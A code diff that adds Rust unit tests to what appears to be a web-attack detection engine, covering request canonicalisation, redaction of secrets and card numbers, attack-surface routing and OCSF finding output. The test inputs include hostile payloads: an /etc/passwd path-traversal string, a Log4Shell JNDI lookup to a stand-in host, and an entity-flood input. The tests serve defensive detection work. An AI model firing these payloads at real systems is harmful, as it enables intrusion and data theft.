+        let adv = format!("GET /search?q={} HTTP/1.1", "&amp".repeat(12_000));
+        let _ = det.canonicalize(&adv);
+        assert!(
+            t0.elapsed().as_millis() < 500,
+            "canonicalize took too long on adversarial &amp flood: {:?}",
+            t0.elapsed()
+        );
+    }
+
+    #[test]
+    fn training_parity_pii_bare_http_envoy_and_ocsf() {
+        let det = CompiledDetectors::new();
+
+        // Bare HTTP without HTTP/1.x and bare URLs route to http_waf
+        let c_bare = det.canonicalize("GET /search?q=1");
+        assert!(c_bare.starts_with("method=GET path=/search query=q=1"), "got: {}", c_bare);
+        assert_eq!(det.detect_surface(&c_bare, "auto"), "http_waf");
+
+        let c_url = det.canonicalize("https://shop.example.com/items?id=9");
+        assert!(c_url.starts_with("method=GET path=/items query=id=9"), "got: {}", c_url);
+        assert_eq!(det.detect_surface(&c_url, "auto"), "http_waf");
+
+        // Bearer token containing LFI traversal must NOT be wiped before LFI detection
+        let lfi_bearer = "GET /api/me HTTP/1.1\nAuthorization: Bearer ../../../../etc/passwd";
+        let c_lfi = det.canonicalize(lfi_bearer);
+        assert!(c_lfi.contains("../../../../etc/passwd"), "LFI in Bearer was redacted: {}", c_lfi);
+        let (_, hit_lfi, _, _) = det.check_syntax(lfi_bearer, &c_lfi, "http_waf", false);
+        assert!(hit_lfi, "missed LFI in Authorization Bearer header");
+
+        // Syntax-safe Luhn PAN and password/API key are redacted
+        let pii_raw = "POST /checkout HTTP/1.1\nX-Api-Key: secret_token_123456\n\npassword=SuperSecret99&card=4532-0151-1283-0366";
+        let c_pii = det.canonicalize(pii_raw);
+        assert!(!c_pii.contains("SuperSecret99"), "password leaked: {}", c_pii);
+        assert!(!c_pii.contains("4532-0151-1283-0366"), "PAN leaked: {}", c_pii);
+        assert!(!c_pii.contains("secret_token_123456"), "X-Api-Key leaked: {}", c_pii);
+        assert!(c_pii.contains("REDACTED_SECRET"));
+        assert!(c_pii.contains("REDACTED_CC"));
+
+        // MCP target extraction matches Python features.py
+        assert_eq!(
+            det.extract_target("op=mcp:github:list_issues actor=Agent/bot", "mcp_agent", None),
+            "mcp:github"
+        );
+
+        // OCSF output includes status_id, confidence_score, and finding_info.attacks
+        let dec = ScoreDecision {
+            tenant_id: "acme".to_string(),
+            entity_id: "203.0.113.9".to_string(),
+            target_id: "route:/search".to_string(),
+            ts: 1_700_000_000.0,
+            dt_sec: 1.0,
+            surface: "http_waf".to_string(),
+            tier: "auto_block".to_string(),
+            event_score: 4.0,
+            entity_score: 4.5,
+            target_entity_score: 0.0,
+            base_score: 4.0,
+            syntax_hit: true,
+            syntax_evidence: "sqli:union_select".to_string(),
+            active_stages: vec![("initial_access".to_string(), 0.95)],
+            latency_ms: 0.4,
+            top_evidence: Vec::new(),
+        };
+        let ocsf = dec.to_ocsf_finding();
+        assert_eq!(ocsf["status_id"], 1);
+        assert!(ocsf["confidence_score"].as_i64().unwrap() >= 95);
+        assert_eq!(ocsf["finding_info"]["attacks"][0]["tactic"]["name"], "initial_access");
+
+        // Envoy HTTP reconstruction keeps attack-bearing boilerplate headers & deterministic XFF
+        let raw_envoy = crate::envoy_grpc::build_envoy_raw_http(
+            "GET",
+            "/home",
+            vec![
+                ("Accept-Language", "${jndi:ldap://evil.test/x}"),
+                ("Accept", "text/html"),
+            ],
+            "",
+        );
+        assert!(raw_envoy.contains("${jndi:ldap://evil.test/x}"));
+        assert!(!raw_envoy.contains("Accept: text/html"));
+        assert_eq!(
+            crate::envoy_grpc::extract_xff_actor("1.1.1.1, 203.0.113.5", false).as_deref(),
+            Some("203.0.113.5")
+        );
+        assert_eq!(
+            crate::envoy_grpc::extract_xff_actor("1.1.1.1, 203.0.113.5", true).as_deref(),
+            Some("1.1.1.1")
+        );
     }
 }
